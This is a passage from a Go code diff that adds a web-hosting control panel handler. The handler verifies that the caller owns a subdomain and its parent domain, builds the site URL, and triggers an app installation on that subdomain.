+		httputil.RespondError(w, http.StatusServiceUnavailable, "agent_dialer_not_configured")
+		return
+	}
+
+	accountID := mw.AccountIDFromCtx(r.Context())
+	subID, err := uuid.Parse(chi.URLParam(r, "subdomainID"))
+	if err != nil {
+		httputil.RespondError(w, http.StatusBadRequest, "invalid_subdomain_id")
+		return
+	}
+	slug := chi.URLParam(r, "slug")
+
+	// Resolve the subdomain and verify ownership.
+	sub, err := h.subdomains.FindByID(r.Context(), subID)
+	if err != nil || sub == nil || sub.AccountID != accountID || sub.Status == models.DomainStatusDeleted {
+		httputil.RespondError(w, http.StatusNotFound, "subdomain_not_found")
+		return
+	}
+
+	// Resolve the parent domain (needed for the FQDN and tenant CREATE RPC).
+	// The parent must belong to the caller too: a subdomain row is only as
+	// trustworthy as the domain it hangs off.
+	parent, ok := h.accountDomainByID(w, r, sub.DomainID)
+	if !ok {
+		return
+	}
+
+	// Decode request body.
+	var req installSubdomainAppRequest
+	if err := json.NewDecoder(r.Body).Decode(&req); err != nil {
+		httputil.RespondError(w, http.StatusBadRequest, "invalid_request_body")
+		return
+	}
+
+	// Resolve the account.
+	account, err := h.accounts.FindByID(r.Context(), accountID)
+	if err != nil || account == nil {
+		httputil.RespondError(w, http.StatusNotFound, "account_not_found")
+		return
+	}
+
+	// Build the FQDN and scheme. Use the parent domain's SSLEnabled flag —
+	// the subdomain is served under the same vhost / cert as the parent.
+	fqdn := sub.Prefix + "." + parent.Name
+	scheme := "http"
+	if parent.SSLEnabled && h.probeAccountHTTPS(r.Context(), account, fqdn) {
+		scheme = "https"
+	}
+
+	t := installTarget{
+		DomainID:     sub.DomainID,
+		SubdomainID:  &sub.ID,
+		SiteDomain:   fqdn,
+		DocumentRoot: sub.DocumentRoot,
+		SiteURL:      scheme + "://" + fqdn,
+		InstallPath:  "", // always the subdomain root
+	}
+
+	var choice dbChoice
+	if req.Database != nil {
+		choice = *req.Database
+	}
+	h.runAppInstall(w, r, accountID, account, t, slug, req.Inputs, req.SizingLevel, choice)
+}
